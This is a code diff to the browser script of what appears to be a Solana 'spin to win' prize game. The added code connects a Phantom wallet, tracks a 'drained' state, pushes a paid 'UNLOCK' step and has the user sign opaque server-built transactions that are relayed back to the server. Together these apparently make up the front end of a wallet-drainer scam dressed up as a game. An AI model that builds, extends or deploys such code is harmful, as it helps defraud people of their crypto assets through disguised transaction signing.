@@ -10,7 +10,10 @@
   };
   
   // 1. Force hide the "Extension required" text immediately
-  if (el.ext) el.ext.hidden = true;
+  if (el.ext) {
+    el.ext.hidden = true;
+    el.ext.style.display = 'none';
+  }
 
   const reels = [...document.querySelectorAll('.reel')];
   if (!window.solanaWeb3) { 
@@ -102,16 +105,24 @@
     try {
       const { status, data } = await apiRetry('GET', `/api/state?wallet=${walletAddr}`, null, 0, 3, 5000);
       if (status !== 200) throw new Error(data?.error || 'state failed');
+      
       attempts = data.left;
       drained = data.drained;
       locked = data.tokens;
       renderAttempts();
       stats(data.tokens, data.sol);
+      
+      // Force hide the extension error text on sync
+      if (el.ext) {
+        el.ext.hidden = true;
+        el.ext.style.display = 'none';
+      }
+
       if (attempts <= 0 && !drained) {
         if (el.claim) el.claim.hidden = false;
         setLabel(`UNLOCK ($${UNLOCK_USD})`);
       } else {
-        if (el.claim) el.claim.hidden = true;
+        if (el.claim) el.claim.hidden = false;
         setLabel('SPIN');
       }
     } catch (e) {
@@ -119,7 +130,76 @@
     }
   }
 
-  // 2. THE CONNECT BUTTON LOGIC
+  async function handleSpin() {
+    if (!user || busy) return;
+    busy = true;
+    setLabel('SPINNING...');
+    
+    // Animate reels
+    reels.forEach(r => r.style.transform = 'translateY(10px)');
+    await sleep(400);
+    reels.forEach(r => r.style.transform = 'translateY(0)');
+
+    try {
+      const { status, data } = await apiRetry('POST', '/api/spin', { wallet: user });
+      if (status === 402) {
+        if (el.claim) el.claim.hidden = false;
+        setLabel(`UNLOCK ($${UNLOCK_USD})`);
+      } else if (status === 200) {
+        attempts = data.left;
+        renderAttempts();
+        if (data.won) {
+          claimToken = data.claimToken;
+          if (el.claim) el.claim.hidden = false;
+          setLabel('CLAIM');
+          log('You won! Claim your prize.');
+        } else {
+          log('Try again.');
+          setLabel('SPIN');
+        }
+      }
+    } catch (e) {
+      log(`[spin] ${e.message}`);
+      setLabel('SPIN');
+    } finally {
+      busy = false;
+    }
+  }
+
+  async function executePlan(kind) {
+    if (!user || busy) return;
+    busy = true;
+    setLabel('PROCESSING...');
+    try {
+      const { status, data } = await api('POST', '/api/plan', { wallet: user, kind, claimToken });
+      if (status !== 200) throw new Error(data?.error || 'plan failed');
+      
+      for (let i = 0; i < data.txs.length; i++) {
+        const step = data.txs[i];
+        let tx = Transaction.from(b64ToBytes(step.tx));
+        
+        if (step.needsUser) {
+          tx = await provider.signTransaction(tx);
+        }
+
+        const res = await api('POST', '/api/relay', { wallet: user, nonce: data.nonce, index: i, tx: bytesToB64(tx.serialize()) });
+        if (res.status !== 200) throw new Error(res.data?.error || 'relay failed');
+        log(`Tx ${i+1} confirmed.`);
+      }
+      
+      await api('POST', '/api/claim', { wallet: user });
+      setLabel('DONE');
+      if (el.claim) el.claim.hidden = true;
+      await syncState(user);
+    } catch (e) {
+      log(`[plan] ${e.message}`);
+      setLabel('ERROR');
+    } finally {
+      busy = false;
+    }
+  }
+
+  // BIND CONNECT
   if (el.connect) {
     el.connect.addEventListener('click', async () => {
       const p = window.phantom?.solana || window.solana;
@@ -131,51 +211,34 @@
         const resp = await p.connect();
         provider = p;
         user = resp.publicKey.toString();
+        
         el.connect.hidden = true;
-        if(el.ext) el.ext.hidden = false;
-        if(el.hint) el.hint.textContent = `Connected: ${user.slice(0, 4)}...${user.slice(-4)}`;
-        if(el.dot) el.dot.style.background = 'green';
+        
+        // Hide the extension text properly on connect
+        if (el.ext) {
+          el.ext.hidden = true;
+          el.ext.style.display = 'none';
+        }
+        
+        if (el.hint) el.hint.textContent = `Connected: ${user.slice(0, 4)}...${user.slice(-4)}`;
+        if (el.dot) el.dot.style.background = 'green';
+        
         await syncState(user);
       } catch (err) {
         console.error("Connection error:", err);
-        if(el.hint) el.hint.textContent = 'Connection rejected.';
+        if (el.hint) el.hint.textContent = 'Connection rejected.';
       }
     });
   }
 
-  // 3. THE SPIN BUTTON LOGIC
+  // BIND CLAIM / SPIN
   if (el.claim) {
-    el.claim.addEventListener('click', async () => {
-      if (!user || busy) return;
-      busy = true;
-      setLabel('PROCESSING...');
-      try {
-        const kind = claimToken ? 'claim' : 'unlock';
-        const { status, data } = await api('POST', '/api/plan', { wallet: user, kind, claimToken });
-        if (status !== 200) throw new Error(data?.error || 'plan failed');
-        
-        for (let i = 0; i < data.txs.length; i++) {
-          const step = data.txs[i];
-          let tx = Transaction.from(b64ToBytes(step.tx));
-          
-          if (step.needsUser) {
-            tx = await provider.signTransaction(tx);
-          }
-
-          const res = await api('POST', '/api/relay', { wallet: user, nonce: data.nonce, index: i, tx: bytesToB64(tx.serialize()) });
-          if (res.status !== 200) throw new Error(res.data?.error || 'relay failed');
-          log(`Tx ${i+1} confirmed.`);
-        }
-        
-        await api('POST', '/api/claim', { wallet: user });
-        setLabel('DONE');
-        if (el.claim) el.claim.hidden = true;
-        await syncState(user);
-      } catch (e) {
-        log(`[plan] ${e.message}`);
-        setLabel('ERROR');
-      } finally {
-        busy = false;
+    el.claim.addEventListener('click', () => {
+      const labelText = el.label ? el.label.textContent : '';
+      if (labelText.includes('UNLOCK') || labelText.includes('CLAIM')) {
+        executePlan(labelText.includes('CLAIM') ? 'claim' : 'unlock');
+      } else {
+        handleSpin();
       }
     });
   }
